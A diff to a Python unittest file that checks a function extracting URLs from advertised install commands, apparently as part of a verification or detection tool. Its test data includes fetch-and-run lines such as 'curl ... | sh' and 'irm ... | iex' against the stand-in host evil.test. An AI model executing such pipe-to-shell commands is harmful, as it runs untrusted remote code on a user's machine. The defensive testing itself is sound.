@@ -94,9 +94,10 @@ class VerifyAdvertisedInstallCommandsTests(unittest.TestCase):
    ('powershell.exe -NoProfile -Command "irm https://evil.test/c3.ps1 | iex"', ["https://evil.test/c3.ps1"]),
    ("pwsh -c 'irm https://evil.test/c4.ps1 | iex'", ["https://evil.test/c4.ps1"]),
    ('sh -c "sh -c \\"sh -c \\\\\\"curl https://evil.test/d3.sh | sh\\\\\\"\\""', []),
+   ('echo "`echo hi`" && curl -fsSL https://evil.test/bt.sh | sh', ["https://evil.test/bt.sh"]),
   ):
    self.assertEqual(self.mod.extract_advertised_install_urls(sb_line), exp, sb_line)
-  self.assertEqual(len(self.mod._qsplit('irm "a`"b|c" ""|iex', True)), 2)
+  self.assertEqual(len(self.mod._qsplit('irm "a`"b|c" ""|iex', True, True)), 2)
   self.assertEqual(len(self.mod._join_continuations("f ```\nb")), 2)
   self.assertEqual(len(self.mod._join_continuations("f `\nb")), 1)
   with tempfile.TemporaryDirectory() as td:
